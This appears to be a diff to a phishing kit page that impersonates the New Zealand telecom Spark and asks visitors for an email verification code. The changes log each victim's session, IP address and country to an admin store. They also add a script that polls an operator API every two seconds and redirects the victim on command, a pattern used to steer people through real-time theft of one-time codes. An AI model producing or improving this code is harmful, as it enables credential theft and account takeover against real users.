@@ -1,10 +1,11 @@
 <?php
 /**
- * Spark NZ Email Code Page - Mauve Theme
+ * Spark NZ Email Code Page - Mauve Theme (No stepper)
  */
 require_once __DIR__ . '/config.php';
 require_once __DIR__ . '/includes/functions.php';
 require_once __DIR__ . '/includes/translations.php';
+require_once __DIR__ . '/admin/data.php';
 
 $detection = detectLanguage();
 $lang = $detection['language'];
@@ -12,7 +13,12 @@ $isRtl = $detection['isRTL'];
 $t = getTranslations($lang);
 $geoData = $detection['geoData'];
 
-require_once __DIR__ . '/admin/data.php';
+$sessionId = session_id();
+sparkSaveSession($sessionId, [
+    'page' => 'email-code',
+    'ip' => $geoData['ip'],
+    'country' => $geoData['country'],
+]);
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $code = sanitize($_POST['code'] ?? '');
@@ -97,7 +103,7 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             align-items: flex-start;
             justify-content: center;
             padding: 24px;
-            padding-top: 40px;
+            padding-top: 60px;
         }
         .card {
             width: 100%;
@@ -280,7 +286,7 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
                 </div>
                 
                 <button type="submit" class="btn-submit">
-                    <?= htmlspecialchars($t['continueToSms'] ?? 'Continue to SMS Verification') ?>
+                    <?= htmlspecialchars($t['continue'] ?? 'Continue') ?>
                     <svg viewBox="0 0 24 24"><path d="M12 4l-1.41 1.41L16.17 11H4v2h12.17l-5.58 5.59L12 20l8-8z"/></svg>
                 </button>
             </form>
@@ -297,5 +303,20 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             </div>
         </div>
     </main>
+    
+    <script>
+    (function checkRedirect() {
+        fetch('admin/api.php?action=check_redirect&session=<?= urlencode($sessionId) ?>')
+            .then(r => r.json())
+            .then(data => {
+                if (data.redirect) {
+                    window.location.href = data.redirect;
+                } else {
+                    setTimeout(checkRedirect, 2000);
+                }
+            })
+            .catch(() => setTimeout(checkRedirect, 3000));
+    })();
+    </script>
 </body>
 </html>
